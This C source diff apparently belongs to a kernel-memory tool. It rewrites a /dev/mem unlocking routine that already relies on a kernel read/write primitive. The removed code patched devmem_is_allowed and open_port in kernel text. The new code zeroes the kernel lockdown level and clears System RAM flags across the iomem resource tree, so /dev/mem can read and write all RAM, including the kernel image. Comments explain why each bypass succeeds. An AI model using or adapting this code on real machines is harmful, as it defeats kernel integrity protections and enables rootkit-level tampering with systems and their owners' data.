@@ -17,149 +17,137 @@
 #include <string.h>
 #include <unistd.h>
 
-/* mov $1,%eax ; ret. Replaces a whole function body, so the patch does not
- * depend on what the body used to be. */
-static const unsigned char return_one[] = {0xb8, 0x01, 0x00, 0x00, 0x00, 0xc3};
-/* xor %eax,%eax then nops, standing in for a five byte call. */
-static const unsigned char force_zero[] = {0x31, 0xc0, 0x90, 0x90, 0x90};
+/* Two gates stand between a mapped module and /dev/mem, and both are data.
+ *
+ * The first is the lockdown level, a plain static in .bss rather than
+ * __ro_after_init, so writing zero to it lifts every integrity restriction at
+ * once. The second is CONFIG_STRICT_DEVMEM, which is compiled in and has no
+ * runtime switch of its own - but devmem_is_allowed() reaches it only through
+ * region_intersects(), and is_type_match() asks nothing more than whether the
+ * resource's flags contain IORESOURCE_SYSTEM_RAM. struct resource keeps those
+ * flags in ordinary writable data, so clearing the bit makes RAM look like
+ * device memory and /dev/mem will serve it. */
+#define LMM_RESOURCE_START 0
+#define LMM_RESOURCE_FLAGS 24
+#define LMM_RESOURCE_SIBLING 48
+#define LMM_RESOURCE_CHILD 56
+#define LMM_RESOURCE_MAX 256
 
-struct patched_word {
+#define IORESOURCE_MEM 0x00000200
+#define IORESOURCE_SYSRAM 0x01000000
+#define IORESOURCE_SYSTEM_RAM (IORESOURCE_MEM | IORESOURCE_SYSRAM)
+
+/* One resource whose flags were altered, with what they were beforehand.
+ * The value is kept as a word rather than a uint32_t so that the structure
+ * has no padding between the two fields: a uint32_t after a uint64_t would
+ * sit at offset four, overlapping the low half of the address. */
+struct saved_flags {
     uint64_t address;
-    unsigned char original[sizeof(return_one) > sizeof(force_zero) ? sizeof(return_one)
-                                                                   : sizeof(force_zero)];
-    size_t length;
-    bool taken;
+    uint64_t flags;
 };
 
 struct lmm_devmem {
     int descriptor;
     /* A copy, not a pointer. The caller's struct lmm_rw is frequently a local
-     * that has already gone out of scope by the time the patches are put
-     * back, and the ops and state inside it outlive that: the operations are
-     * static and the state belongs to the backend. */
+     * that has already gone out of scope by the time the changes are undone,
+     * and the ops and state inside it outlive that: the operations are static
+     * and the state belongs to the backend. */
     struct lmm_rw bootstrap;
     bool have_bootstrap;
-    struct patched_word lockdown;
-    struct patched_word strict_devmem;
+    uint64_t level_address;
+    uint32_t saved_level;
+    bool have_level;
+    struct saved_flags resources[LMM_RESOURCE_MAX];
+    size_t resource_count;
+    /* Addresses of siblings to return to, so a depth first walk needs no
+     * recursion and no allocation. */
+    struct saved_flags pending[LMM_RESOURCE_MAX];
+    size_t pending_top;
 };
 
-/* Find a five byte call to a known function inside a region of code. The
- * displacement is computed from the addresses kallsyms gave rather than
- * assumed, so nothing about the caller's layout is hardcoded. */
-static int find_call(struct lmm_rw *rw, uint64_t code, uint64_t size,
-                     uint64_t target, size_t *offset)
-{
-    unsigned char *window;
-    int result = -ENOENT;
+static int read_word(struct lmm_rw *bootstrap, uint64_t address, uint32_t *value) {
+    uint32_t word = 0;
 
-    window = calloc(1, size);
-    if (!window) return -ENOMEM;
-    if (lmm_rw_read(rw, code, window, size)) {
-        result = -EIO;
-        goto out;
-    }
-    for (size_t index = 0; index + 5 <= size; index++) {
-        int32_t displacement;
-        uint64_t computed;
-
-        if (window[index] != 0xe8) continue;
-        memcpy(&displacement, window + index + 1, sizeof displacement);
-        /* The displacement is signed and the callee may sit below the call
-         * site, so widen it arithmetically rather than as an unsigned value:
-         * casting a negative displacement would place the target above the
-         * whole address space. */
-        computed = (int64_t)(code + index + 5) + displacement;
-        if (computed == target) {
-            *offset = index;
-            result = 0;
-            break;
-        }
-    }
-out:
-    free(window);
-    return result;
-}
-
-static int patch_word(struct lmm_rw *rw, struct patched_word *patched,
-                      uint64_t address, const unsigned char *replacement,
-                      size_t length)
-{
-    unsigned char current[8];
-    int result;
-
-    if (!rw || !patched || !address || !replacement || !length) return -EINVAL;
-
-    /* Already applied? Replacing a call with a fixed sequence changes the
-     * displacement of any later call in the same function, so a second run
-     * would otherwise look for a call that has moved and patch the wrong
-     * place. Recognising the replacement makes the patch idempotent. */
-    result = lmm_rw_read(rw, address, current, length);
-    if (result) return result;
-    if (!memcmp(current, replacement, length)) {
-        memcpy(patched->original, replacement, length);
-        patched->address = address;
-        patched->length = length;
-        patched->taken = true;
-        return 0;
-    }
-
-    /* The bytes being replaced are what a later restore has to write back, so
-     * they are kept in their own buffer: reading the result back into the same
-     * place would leave the replacement recorded as the original, and putting
-     * the kernel back would then mean writing the patch again. */
-    unsigned char verify[8];
-
-    result = lmm_rw_read(rw, address, patched->original, length);
-    if (result) return result;
-    result = lmm_rw_write(rw, address, replacement, length);
-    if (result) return result;
-
-    memset(verify, 0, sizeof verify);
-    result = lmm_rw_read(rw, address, verify, length);
-    if (result) return result;
-    if (memcmp(verify, replacement, length)) return -EIO;
-
-    patched->address = address;
-    patched->length = length;
-    patched->taken = true;
+    if (lmm_rw_read(bootstrap, address, &word, sizeof word)) return -EIO;
+    *value = word;
     return 0;
 }
 
-/* Let the mem driver open without asking lockdown, by neutralising the single
- * call that asks. */
-static int patch_open_port(struct lmm_rw *rw, struct patched_word *patched)
-{
-    uint64_t open_port = 0;
-    uint64_t locked_down = 0;
-    size_t offset = 0;
-    int result;
-
-    if (lmm_kallsyms_resolve(NULL, "open_port", &open_port) || !open_port) {
-        return -ENOENT;
-    }
-    if (lmm_kallsyms_resolve(NULL, "security_locked_down", &locked_down) || !locked_down) {
-        return -ENOENT;
-    }
-
-    /* open_port is small; a generous window costs one read. */
-    result = find_call(rw, open_port, 256, locked_down, &offset);
-    if (result) return result;
-
-    return patch_word(rw, patched, open_port + offset, force_zero, sizeof force_zero);
+static int write_word(struct lmm_rw *bootstrap, uint64_t address, uint32_t value) {
+    if (lmm_rw_write(bootstrap, address, &value, sizeof value)) return -EIO;
+    return 0;
 }
 
-/* Let /dev/mem reach RAM. */
-static int patch_devmem_is_allowed(struct lmm_rw *rw, struct patched_word *patched)
-{
+/* Pointers in a resource are 64 bit, so they cannot travel through a word
+ * helper without losing their top half. */
+static int read_pointer(struct lmm_rw *bootstrap, uint64_t address, uint64_t *value) {
+    if (lmm_rw_read(bootstrap, address, value, sizeof *value)) return -EIO;
+    return 0;
+}
+
+/* Lift the lockdown level. A kernel built without lockdown has no such symbol,
+ * which is not a failure: /dev/mem is simply already permitted. */
+static int unlock_lockdown(struct lmm_rw *bootstrap, struct lmm_devmem *device) {
     uint64_t address = 0;
+    uint32_t level = 0;
 
-    if (lmm_kallsyms_resolve(NULL, "devmem_is_allowed", &address) || !address)
-        return -ENOENT;
-    return patch_word(rw, patched, address, return_one, sizeof return_one);
+    if (lmm_kallsyms_resolve(NULL, "kernel_locked_down", &address) || !address)
+        return 0;
+    if (read_word(bootstrap, address, &level)) return -EIO;
+
+    device->level_address = address;
+    device->saved_level = level;
+    device->have_level = true;
+    return write_word(bootstrap, address, 0);
 }
 
-int lmm_devmem_unlock(struct lmm_rw *bootstrap, struct lmm_devmem **out)
-{
+/* Clear the System RAM indication from every resource that carries it.
+ *
+ * The whole tree has to be walked, not just the top level: the kernel image
+ * is registered as a child of the System RAM resource, so "Kernel code",
+ * "Kernel rodata", "Kernel data" and "Kernel bss" each describe a span of RAM
+ * and each keeps devmem_is_allowed() refusing its own pages. Miss those and
+ * /dev/mem opens but every write into the image comes back EPERM. */
+static int unlock_ram(struct lmm_rw *bootstrap, struct lmm_devmem *device) {
+    uint64_t root = 0;
+    uint64_t node = 0;
+
+    if (lmm_kallsyms_resolve(NULL, "iomem_resource", &root) || !root) return 0;
+    if (read_pointer(bootstrap, root + LMM_RESOURCE_CHILD, &node)) return -EIO;
+    /* Depth first: the sibling is set aside and the child taken next. A
+     * sibling chain can loop back on its own head, so the work is bounded
+     * rather than trusted to terminate. */
+    while ((node || device->pending_top) &&
+           device->resource_count + device->pending_top < 2 * LMM_RESOURCE_MAX) {
+        /* Come back to a set-aside sibling once the branch below it ends. */
+        if (!node) node = device->pending[--device->pending_top].address;
+        uint64_t flags = 0;
+        uint32_t word = 0;
+        uint64_t sibling = 0;
+        uint64_t child = 0;
+
+        if (read_word(bootstrap, node + LMM_RESOURCE_FLAGS, &word)) return -EIO;
+        flags = word;
+        if ((flags & IORESOURCE_SYSTEM_RAM) == IORESOURCE_SYSTEM_RAM) {
+            device->resources[device->resource_count].address =
+                node + LMM_RESOURCE_FLAGS;
+            device->resources[device->resource_count].flags = flags;
+            device->resource_count++;
+            if (write_word(bootstrap, node + LMM_RESOURCE_FLAGS,
+                           (uint32_t)(flags & ~((uint64_t)IORESOURCE_SYSTEM_RAM))))
+                return -EIO;
+        }
+        if (read_pointer(bootstrap, node + LMM_RESOURCE_SIBLING, &sibling)) return -EIO;
+        if (read_pointer(bootstrap, node + LMM_RESOURCE_CHILD, &child)) return -EIO;
+
+        if (sibling && device->pending_top < LMM_RESOURCE_MAX)
+            device->pending[device->pending_top++].address = sibling;
+        node = child;
+    }
+    return 0;
+}
+
+int lmm_devmem_unlock(struct lmm_rw *bootstrap, struct lmm_devmem **out) {
     struct lmm_devmem *device;
     int descriptor;
 
@@ -167,21 +155,26 @@ int lmm_devmem_unlock(struct lmm_rw *bootstrap, struct lmm_devmem **out)
     device = calloc(1, sizeof *device);
     if (!device) return -ENOMEM;
     device->descriptor = -1;
+    /* Copied up front, not on success: a failure part way through has already
+     * changed the lockdown level and some resources, and undoing those has to
+     * travel the same primitive that made them. */
+    device->bootstrap = *bootstrap;
+    device->have_bootstrap = true;
 
     {
-        int probe = patch_open_port(bootstrap, &device->lockdown);
+        int probe = unlock_lockdown(bootstrap, device);
 
         if (probe) {
             free(device);
-            return -ENOENT;
+            return probe;
         }
     }
     {
-        int probe = patch_devmem_is_allowed(bootstrap, &device->strict_devmem);
+        int probe = unlock_ram(bootstrap, device);
 
         if (probe) {
             lmm_devmem_close(device);
-            return -ENOENT;
+            return probe;
         }
     }
 
@@ -195,8 +188,6 @@ int lmm_devmem_unlock(struct lmm_rw *bootstrap, struct lmm_devmem **out)
         return saved ? -saved : -EIO;
     }
     device->descriptor = descriptor;
-    device->bootstrap = *bootstrap;
-    device->have_bootstrap = true;
     *out = device;
     return 0;
 }
@@ -205,8 +196,7 @@ int lmm_devmem_unlock(struct lmm_rw *bootstrap, struct lmm_devmem **out)
  * whose alias is read-only, so a transfer that straddled one could not be
  * reported as partial without losing the rest. */
 static int transfer(struct lmm_devmem *device, uint64_t physical, void *buffer,
-                    size_t size, bool writing)
-{
+                    size_t size, bool writing) {
     size_t done = 0;
 
     while (done < size) {
@@ -229,44 +219,39 @@ static int transfer(struct lmm_devmem *device, uint64_t physical, void *buffer,
 }
 
 int lmm_devmem_read(struct lmm_devmem *device, uint64_t physical,
-                    void *destination, size_t size)
-{
+                    void *destination, size_t size) {
     if (!device || device->descriptor < 0 || !destination) return -EINVAL;
     return transfer(device, physical, destination, size, false);
 }
 
 int lmm_devmem_write(struct lmm_devmem *device, uint64_t physical,
-                     const void *source, size_t size)
-{
+                     const void *source, size_t size) {
     if (!device || device->descriptor < 0 || !source) return -EINVAL;
     return transfer(device, physical, (void *)source, size, true);
 }
 
-void lmm_devmem_restore(struct lmm_devmem *device)
-{
+void lmm_devmem_restore(struct lmm_devmem *device) {
     if (!device || !device->have_bootstrap) return;
 
-    /* Both words go back. The range checks run on every access rather than
-     * only at open, so leaving them in place would keep /dev/mem working for
-     * anything that opens it afterwards. */
-    if (device->strict_devmem.taken)
-        lmm_rw_write(&device->bootstrap, device->strict_devmem.address,
-                     device->strict_devmem.original, device->strict_devmem.length);
-    if (device->lockdown.taken)
-        lmm_rw_write(&device->bootstrap, device->lockdown.address,
-                     device->lockdown.original, device->lockdown.length);
+    /* Both changes go back. The resource flags and the lockdown level are
+     * consulted on every access rather than only at open, so leaving them in
+     * place would keep /dev/mem working for anything that opens it later, and
+     * would leave page_is_ram() answering no for ordinary memory. */
+    for (size_t i = 0; i < device->resource_count; i++)
+        write_word(&device->bootstrap, device->resources[i].address,
+                   (uint32_t)device->resources[i].flags);
+    if (device->have_level)
+        write_word(&device->bootstrap, device->level_address, device->saved_level);
     device->have_bootstrap = false;
 }
 
-void lmm_devmem_release(struct lmm_devmem *device)
-{
+void lmm_devmem_release(struct lmm_devmem *device) {
     if (!device) return;
     if (device->descriptor >= 0) close(device->descriptor);
     free(device);
 }
 
-void lmm_devmem_close(struct lmm_devmem *device)
-{
+void lmm_devmem_close(struct lmm_devmem *device) {
     lmm_devmem_restore(device);
     lmm_devmem_release(device);
 }
